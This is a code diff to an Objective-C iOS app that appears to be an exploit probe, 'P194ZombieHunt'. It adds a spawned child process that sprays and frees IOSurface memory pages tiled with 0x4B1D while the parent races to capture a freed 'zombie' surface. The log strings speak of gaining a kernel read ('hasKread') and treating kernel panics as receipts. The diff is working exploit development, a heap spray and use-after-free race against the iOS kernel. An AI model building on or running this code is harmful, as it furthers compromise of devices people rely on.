@@ -50,11 +50,14 @@
 #import <stdatomic.h>
 #import <stdlib.h>
 #import <string.h>
+#import <spawn.h>
 #import <sys/socket.h>
+#import <sys/wait.h>
 #import <time.h>
 #import <unistd.h>
+extern char **environ;
 
-#define P194_BUILD   @"p194-zombiehunt-v2-threaded"
+#define P194_BUILD   @"p194-zombiehunt-v2p5-childguest"
 #define P194_ATTEMPTS 3
 #define P194_SECONDS  8
 #define P194_ROUNDS   8
@@ -184,6 +187,64 @@ static void *p194_r2(void *u) {
 
 @implementation P194ZombieHunt
 
+/* v2.5 THE CHILD GUEST: the tap spawns OUR OWN BINARY as a second process
+   with --p194-guest; the child churns 0x4B1D-tiled 0x4000 surfaces in its
+   OWN task (own address space, own IOSurfaceClient) for ~2 minutes, then
+   exits. No second install, no manual coordination: one install, one tap.
+   This runs in the app init BEFORE any UI — the SpawnAttrsProbe --sb-child
+   pattern, applied to the guest role. */
++ (void)runChildIfNeeded {
+    NSArray *a = [[NSProcessInfo processInfo] arguments];
+    if (![a containsObject:@"--p194-guest"]) return;
+    /* child body: resolve, churn, exit */
+    void *(*cr)(CFDictionaryRef) = (void *(*)(CFDictionaryRef))dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
+    uint32_t (*gi)(void *) = (uint32_t (*)(void *))dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
+    void *(*ba)(void *) = (void *(*)(void *))dlsym(RTLD_DEFAULT, "IOSurfaceGetBaseAddress");
+    if (cr && ba) {
+        int32_t w = 64, h = 64, bpe = 4, bpr = w * 4, as = w * h * 4;
+        const int32_t vv[5] = { w, h, bpe, bpr, as };
+        const void *keys[5] = { CFSTR("IOSurfaceWidth"), CFSTR("IOSurfaceHeight"),
+            CFSTR("IOSurfaceBytesPerElement"), CFSTR("IOSurfaceBytesPerRow"),
+            CFSTR("IOSurfaceAllocSize") };
+        CFNumberRef n[5];
+        for (int i = 0; i < 5; i++) n[i] = CFNumberCreate(NULL, kCFNumberSInt32Type, &vv[i]);
+        CFDictionaryRef d = CFDictionaryCreate(NULL, keys, (const void **)n, 5,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        for (int i = 0; i < 5; i++) CFRelease(n[i]);
+        time_t deadline = time(NULL) + 120;
+        uint64_t made = 0;
+        while (time(NULL) < deadline) {
+            void *v = cr(d);
+            if (!v) { usleep(1000); continue; }
+            void *b = ba(v);
+            if (b) {
+                volatile uint16_t *u = (volatile uint16_t *)b;
+                for (size_t k = 0; k < 0x4000 / 2; k++) u[k] = 0x4B1D;  /* fill the WHOLE page */
+            }
+            (void)gi;
+            made++;
+            CFRelease(v);   /* the whole point: another task's create/free churn */
+        }
+        (void)made;
+        if (d) CFRelease(d);
+    }
+    _exit(0);
+}
+
+static pid_t p194_spawn_guest(void) {
+    char exe[1024];
+    uint32_t sz = sizeof exe;
+    if (_NSGetExecutablePath(exe, &sz) != 0) return -1;
+    char *argv[] = { exe, (char *)"--p194-guest", NULL };
+    pid_t pid = -1;
+    posix_spawnattr_t attr;
+    posix_spawnattr_init(&attr);
+    int rc = posix_spawn(&pid, exe, NULL, &attr, argv, environ);
+    posix_spawnattr_destroy(&attr);
+    if (rc != 0) return -rc;
+    return pid;
+}
+
 + (NSString *)tap {
     NSMutableString *log = [NSMutableString string];
     NSString *docs = NSSearchPathForDirectoriesInDomains(
@@ -234,6 +295,11 @@ static void *p194_r2(void *u) {
     }
 
     /* ---- S1: threaded capture + discriminate (up to P194_ATTEMPTS races) ---- */
+    pid_t guest = p194_spawn_guest();
+    L([NSString stringWithFormat:@"guest child: %s (pid %d) — churns 0x4B1D-tiled surfaces in its own task for ~120 s",
+       guest > 0 ? @"SPAWNED" : @"spawn FAILED (running without the child guest)",
+       (int)guest]);
+    if (guest > 0) usleep(300000);   /* let the churn ramp before the race */
     void *zombie = NULL; uint32_t zsid = 0; void *zbase = NULL;
     uint64_t foreignDump[8] = {0};
     uint32_t z_rt = 0, z_sz = 0;
@@ -292,6 +358,7 @@ static void *p194_r2(void *u) {
     }
     if (!zombie) {
         L(@"no zombie captured this tap — honest negative; re-tap re-rolls it.");
+        if (guest > 0) { kill(guest, SIGKILL); waitpid(guest, NULL, 0); }
         L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
         if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
         return log;
@@ -356,6 +423,7 @@ static void *p194_r2(void *u) {
           @"readable this tap. Honest negative; re-tap re-rolls.");
 
     CFRelease(zombie);
+    if (guest > 0) { kill(guest, SIGKILL); waitpid(guest, NULL, 0); }
     L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
     if (lfd >= 0) { fcntl(lfd, F_FULLFSYNC); close(lfd); }
     return log;
